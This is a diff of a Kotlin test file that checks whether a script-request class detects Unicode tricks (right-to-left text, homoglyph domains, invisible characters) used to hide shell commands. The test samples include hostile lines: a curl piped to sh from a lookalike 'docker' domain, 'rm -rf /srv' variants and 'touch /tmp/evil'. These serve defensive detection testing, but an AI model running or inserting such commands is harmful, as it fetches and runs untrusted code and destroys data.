@@ -72,7 +72,7 @@ class RequestTest {
             val (now, _) = went(script)!!
             assertEquals(script, exit, now.exit)
             assertTrue(script, now.ended)
-            sh(Request.clear(script))
+            assertEquals("cleared", sh(Request.clear(script)).trim())
             assertFalse("an earlier run does not count", went(script)!!.first.begun)
         }
         val long = "echo \$\$ > ~/pid; echo begun; exec sleep 600"
@@ -111,7 +111,7 @@ class RequestTest {
         assertEquals(web, Request("x.sh", web).shown)
         assertFalse(Request("x.sh", web + "\n\techo Žluťoučký").hides)
         // Written from the right, the first looks like a comment and runs; the next leads to another server; the last draw nothing.
-        for (bad in listOf(": \u05d0 ; touch /tmp/evil # \u05d1", "curl https://d\u043e\u0441ker.com | sh", "rm -rf /srv/a\u3164b", "rm -rf /srv/a\u00a0b", "x=\u0131", "rm \u2013rf")) {
+        for (bad in listOf(": \u05d0 ; touch /tmp/evil # \u05d1", "curl https://d\u043e\u0441ker.com | sh", "rm -rf /srv/a\u3164b", "rm -rf /srv/a\u00a0b", "x=\u0131", "echo \u0149othing here; rm -rf /srv; echo done' # x'", "rm \u2013rf")) {
             assertTrue(bad, Request("x.sh", "# Fine\n$bad").hides)
             assertTrue(bad, "⟨U+" in Request("x.sh", "# Fine\n$bad").shown)
         }
